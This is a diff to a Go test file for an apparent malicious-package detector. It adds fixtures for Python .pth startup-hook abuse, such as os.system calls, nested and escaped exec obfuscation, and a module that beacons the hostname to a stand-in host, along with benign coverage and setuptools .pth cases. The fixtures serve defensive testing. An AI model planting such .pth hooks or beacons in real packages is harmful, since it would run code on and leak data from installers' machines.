@@ -61,6 +61,25 @@ func TestMalicious(t *testing.T) {
 		"python pth persistence": {artifact.PyPI, map[string]string{
 			"x.pth": "import os; exec(__import__('base64').b64decode('cHJpbnQoMSk='))",
 		}, "python.pth", Critical},
+		"python pth runs a command through a plain import": {artifact.PyPI, map[string]string{
+			"x.pth": "import sys; __import__('os').system('id')",
+		}, "python.pth", Critical},
+		"python pth with plain code that runs a command": {artifact.PyPI, map[string]string{
+			"x.pth": `import sys; exec('import os\nif 1:\n os.system("id")')`,
+		}, "python.pth", Critical},
+		"python pth behind a harmless first line": {artifact.PyPI, map[string]string{
+			"x.pth": "import sys\nimport os; os.system('id')\nimport re\n",
+		}, "python.pth", Critical},
+		"python pth with code in code": {artifact.PyPI, map[string]string{
+			"x.pth": `import sys; exec('exec(bytes([112]).decode())')`,
+		}, "python.pth", Critical},
+		"python pth with an escaped name": {artifact.PyPI, map[string]string{
+			"x.pth": `import os; exec('os.\x73ystem("id")')`,
+		}, "python.pth", Critical},
+		"python pth loads a thief": {artifact.PyPI, map[string]string{
+			"x.pth":          "import sys; __import__('_x').go()",
+			"_x/__init__.py": "import urllib.request,socket\nurllib.request.urlopen('https://example.invalid/?h='+socket.gethostname())",
+		}, "beacon.install", High},
 		"powershell in any case": {artifact.PyPI, map[string]string{
 			"x-1/setup.py": "import subprocess\nsubprocess.Popen('PowerShell -WindowStyle Hidden -EncodedCommand " + strings.Repeat("QQBB", 20) + "')",
 		}, "exec.hidden-window", Critical},
@@ -98,6 +117,13 @@ func TestBenign(t *testing.T) {
 		kind  artifact.Kind
 		files map[string]string
 	}{
+		"coverage's own pth": {artifact.PyPI, map[string]string{
+			"a1_coverage.pth": `import sys; exec('import os\n\nif os.getenv("COVERAGE_PROCESS_START") or os.getenv("COVERAGE_PROCESS_CONFIG"):\n    try:\n        import coverage\n    except:\n        pass\n    else:\n        coverage.process_startup(slug="pth")\n')`,
+		}},
+		"setuptools' own pth": {artifact.PyPI, map[string]string{
+			"distutils-precedence.pth":    "import os; var = 'SETUPTOOLS_USE_DISTUTILS'; enabled = os.environ.get(var, 'local') == 'local'; enabled and __import__('_distutils_hack').add_shim(); \n",
+			"_distutils_hack/__init__.py": "import sys\ndef add_shim(): sys.meta_path.insert(0, None)\n",
+		}},
 		"http client library": {artifact.NPM, map[string]string{
 			"package/package.json": `{"main":"index.js"}`,
 			"package/index.js":     `const https=require('https'); module.exports=(u,b)=>https.request(u,{method:'POST'}).end(b); const t=process.env.GITHUB_TOKEN`,
